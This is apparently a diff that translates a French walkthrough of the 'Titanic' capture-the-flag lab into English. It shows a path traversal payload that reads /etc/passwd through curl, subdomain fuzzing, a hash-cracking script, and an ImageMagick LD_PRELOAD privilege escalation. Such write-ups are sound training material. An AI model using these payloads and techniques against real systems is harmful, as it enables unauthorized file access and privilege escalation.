@@ -34,21 +34,21 @@ layout:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (561).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (562).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.55 -oG allPorts
@@ -56,9 +56,9 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.55 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (563).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (22,80)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (22.80)
 
 ```bash
 nmap -sCV -p22,80 10.10.11.55 -oN targeted
@@ -66,21 +66,21 @@ nmap -sCV -p22,80 10.10.11.55 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (564).png" alt=""><figcaption></figcaption></figure>
 
-On ajoute ensuite l'IP à notre fichier `/etc/hosts` :
+We then add the IP to our `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/image (565).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### Analyse du port 80 (HTTP)
+### Scanning port 80 (HTTP)
 
 ####
 
 <figure><img src="../../../.gitbook/assets/image (566).png" alt=""><figcaption></figcaption></figure>
 
-### Analyse du port 80 (HTTP)
+### Scanning port 80 (HTTP)
 
-#### Détection des technologies
+#### Technology detection
 
-Avec `wappalyzer`, on identifie que le site utilise **Flask et Python**
+With `wappalyzer`, we identify that the site uses **Flask and Python**
 
 <figure><img src="../../../.gitbook/assets/image (568).png" alt="" width="349"><figcaption></figcaption></figure>
 
@@ -88,13 +88,13 @@ Avec `wappalyzer`, on identifie que le site utilise **Flask et Python**
 
 <figure><img src="../../../.gitbook/assets/image (569).png" alt="" width="423"><figcaption></figcaption></figure>
 
-Le site propose une option pour commander un voyage, qui retourne un fichier JSON.
+The site offers an option to order a trip, which returns a JSON file.
 
 <figure><img src="../../../.gitbook/assets/image (570).png" alt="" width="563"><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (571).png" alt="" width="563"><figcaption></figcaption></figure>
 
-En interceptant la requête avec **Burp Suite**, on remarque un paramètre `download` qui permet d'accéder aux fichiers :
+By intercepting the request with **Burp Suite**, we notice a `download` parameter which allows access to the files:
 
 <figure><img src="../../../.gitbook/assets/image (572).png" alt=""><figcaption></figcaption></figure>
 
@@ -102,7 +102,7 @@ En interceptant la requête avec **Burp Suite**, on remarque un paramètre `down
 /download?ticket=9bff28d2-2f3a-4e5d-8879-576eb1dadf8b.json
 ```
 
-On teste une inclusion de fichier :
+We test a file inclusion:
 
 ```
 /download?ticket=/etc/passwd
@@ -112,19 +112,19 @@ On teste une inclusion de fichier :
 
 <figure><img src="../../../.gitbook/assets/image (574).png" alt=""><figcaption></figcaption></figure>
 
-Avec `curl` :
+With `curl`:
 
 ```
 curl -s --path-as-is http://titanic.htb/download?ticket=/etc/passwd
 ```
 
-On récupère les utilisateurs système, dont **developer**.
+We retrieve the system users, including **developer**.
 
 <figure><img src="../../../.gitbook/assets/image (575).png" alt=""><figcaption></figcaption></figure>
 
 ### Fuzzing des sous-domaines
 
-On recherche des sous-domaines avec **Gobuster** :
+We search for subdomains with **Gobuster**:
 
 ```bash
 gobuster vhost -u http://titanic.htb/ --append-domain -w /usr/share/SecLists/Discovery/DNS/subdomains-top1million-110000.txt -t 100 -r
@@ -132,21 +132,21 @@ gobuster vhost -u http://titanic.htb/ --append-domain -w /usr/share/SecLists/Dis
 
 <figure><img src="../../../.gitbook/assets/image (576).png" alt=""><figcaption></figcaption></figure>
 
-On découvre **dev.titanic.htb**, qu'on ajoute à `/etc/hosts`.
+We discover **dev.titanic.htb**, which we add to `/etc/hosts`.
 
 <figure><img src="../../../.gitbook/assets/image (577).png" alt="" width="563"><figcaption></figcaption></figure>
 
 ## Exploitation de Gitea
 
-Sur le sous-domaine **dev**, on trouve une instance **Gitea**.
+On the **dev** subdomain, we find a **Gitea** instance.
 
 <figure><img src="../../../.gitbook/assets/image (578).png" alt=""><figcaption></figcaption></figure>
 
-#### Création d'un utilisateur
+#### Creating a user
 
 <figure><img src="../../../.gitbook/assets/image (579).png" alt=""><figcaption></figcaption></figure>
 
-On trouve un mot de passe stocké en clair (base de donnée):
+We find a password stored in plain text (database):
 
 <figure><img src="../../../.gitbook/assets/image (582).png" alt=""><figcaption></figcaption></figure>
 
@@ -189,7 +189,7 @@ e531d398946137baea70ed6a680a54385ecff131309c0bd8f225f284406b7cbc8efc5dbef30bf168
 b8dc26d526439f6f2f4523fa8ea522a2
 ```
 
-On utilise un script Python pour casser le hash :
+We use a Python script to break the hash:
 
 ```python
 import hashlib
@@ -227,7 +227,7 @@ dictionary_file = '/usr/share/wordlists/rockyou.txt'
 find_matching_password(dictionary_file, target_hash, salt)
 ```
 
-#### - Le mot de passe trouvé est **25282528**.
+#### - The password found is **25282528**.
 
 <figure><img src="../../../.gitbook/assets/image (590).png" alt=""><figcaption></figcaption></figure>
 
@@ -247,7 +247,7 @@ ssh developer@ticanic.htb
 
 ### Cron Job - Exploitation d'ImageMagick
 
-Dans `/opt/`, on trouve un script `script.sh` exécuté automatiquement
+In `/opt/`, we find a script `script.sh` executed automatically
 
 <figure><img src="../../../.gitbook/assets/image (591).png" alt=""><figcaption></figcaption></figure>
 
@@ -257,9 +257,9 @@ truncate -s 0 metadata.log
 find /opt/app/static/assets/images/ -type f -name "*.jpg" | xargs /usr/bin/magick identify >> metadata.log
 ```
 
-> Ce script shell commence par se déplacer dans le dossier `/opt/app/static/assets/images`, puis il vide le fichier `metadata.log` s'il existe. Ensuite, il recherche tous les fichiers `.jpg` dans ce répertoire et utilise la commande `identify` d'ImageMagick pour extraire leurs métadonnées (taille, format, profondeur de couleur, etc.). Ces informations sont ensuite enregistrées dans `metadata.log`. Ainsi, ce script permet de générer un fichier de métadonnées mis à jour pour toutes les images JPG présentes dans le dossier spécifié.
+> This shell script first moves to the `/opt/app/static/assets/images` folder, then it dumps the `metadata.log` file if it exists. Then it searches for all `.jpg` files in that directory and uses ImageMagick's `identify` command to extract their metadata (size, format, color depth, etc.). This information is then saved in `metadata.log`. Thus, this script allows you to generate an updated metadata file for all JPG images present in the specified folder.
 
-Le script utilise **ImageMagick**, une version vulnérable.
+The script uses **ImageMagick**, a vulnerable version.
 
 ```bash
 magicks --version
@@ -269,7 +269,7 @@ magicks --version
 
 ### Exploitation via `LD_PRELOAD`
 
-On crée un fichier `a.c` :
+We create a `a.c` file:
 
 ```c
 #include <stdio.h>
@@ -293,7 +293,7 @@ gcc -fPIC -shared -o ./libxcb.so.1 a.c -nostartfiles
 
 <figure><img src="../../../.gitbook/assets/image (597).png" alt=""><figcaption></figcaption></figure>
 
-On l'ajoute au répertoire surveillé et exécutable par `ImageMagick`. Ensuite, on exécute :
+We add it to the directory monitored and executable by `ImageMagick`. Then, we execute:
 
 ```bash
 su root
